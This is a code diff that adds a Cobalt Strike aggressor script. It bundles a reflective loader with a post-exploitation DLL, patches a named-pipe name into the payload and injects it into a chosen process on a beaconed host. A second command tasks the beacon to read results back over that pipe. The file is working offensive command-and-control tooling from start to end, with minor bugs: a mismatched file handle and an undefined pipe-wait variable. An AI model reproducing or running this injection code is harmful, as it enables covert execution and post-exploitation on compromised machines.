@@ -1,0 +1,87 @@
+import beacon.CommandBuilder;
+
+$pipe_stomp_me_name = "A_LONG_PLACEHOLDER_TO_STOMP_THE_ACTUAL_PIPE_NAME";
+$pipe_stomp_name = "sillyPipeName";
+$relative_udrl_path = "loader/udrl.bin";
+$relative_dll_path = "bin/postex.dll";
+$rdll_out_path = "/tmp/postexrdll.dll";
+
+alias rdll-exec {
+    $pid = $2;
+    $beacon_id = $1;
+    $barch = beacon_info($beacon_id, "barch");
+    
+    if ($pid == $null){
+        $pid = beacon_info($beacon_id, "pid");
+    }
+
+    $handle_udrl = openf(script_resource($relative_udrl_path));
+    $udrl_data = readb($handle_udrl, -1);
+    closef($handle_udrl);
+
+    $handle_dll = openf(script_resource($relative_dll_path));
+    $dll_data = readb($handle_dll, -1);
+    closef($handle_udrl);
+
+    $rdll = $udrl_data . $dll_data;
+    
+    println("[RDLL-EXEC] Loader size " . strlen($udrl_data) . " :: DLL size " . strlen($dll_data) . " :: RDLL size " . strlen($rdll));
+
+    $max_len = strlen($pipe_stomp_me_name);
+    $pipe_len = strlen($pipe_stomp_name);
+    $padding_len = $max_len - $pipe_len;
+    if ($max_len < $pipe_len) {
+        berror($beacon_id, "Pipe name longer than placeholder");
+        return;
+    }
+    if ($padding_len > 0) {
+        $i = 0;
+        while ($i < $padding_len) {
+            $null_padding = $null_padding . chr(0);
+            $i = $i + 1;
+        }
+        $pipe_stomp_name = $pipe_stomp_name . $null_padding;
+    }
+
+    $rdll = strrep($rdll, $pipe_stomp_me_name, $pipe_stomp_name);
+
+    $handle = openf(">" . $rdll_out_path);
+    writeb($handle, $rdll);
+    closef($handle);
+   
+    println($beacon_id . " " . $pid . " " . $barch . " " . $rdll_out_path);
+    bshinject($beacon_id, $pid, $barch, $rdll_out_path);
+}
+
+alias rdll-read {
+    local('$barch $beacon_id $pid $cmd $builder $job_type $callback_type $description $job');
+    $beacon_id = $1;
+    $pid = $2; # Optional pid
+    $job_type = 40;
+    $callback_type = 32;
+    $description = "pipe read";
+
+    # Get current beacon info
+    $barch = beacon_info($beacon_id, "barch");
+
+    if ($barch != "x64") {
+        berror($1, "This script only supports x64 processes");
+        return;
+    }
+
+    # If pid was not passed in, local injection
+    if ($pid == $null){
+        $pid = beacon_info($beacon_id, "pid");
+    }
+
+    # Use command builder to read from pipe
+    $builder = [new CommandBuilder];
+    [$builder setCommand: $job_type];
+    [$builder addInteger: parseNumber($pid)];
+    [$builder addShort: $callback_type];
+    [$builder addShort: $pipe_wait];
+    [$builder addLengthAndString: "\\\\.\\pipe\\" . $pipe_stomp_name];
+    [$builder addLengthAndString: $description];
+    $job = [$builder build];
+    call("beacons.task", $null, $beacon_id, cast($job, 'b'));
+}
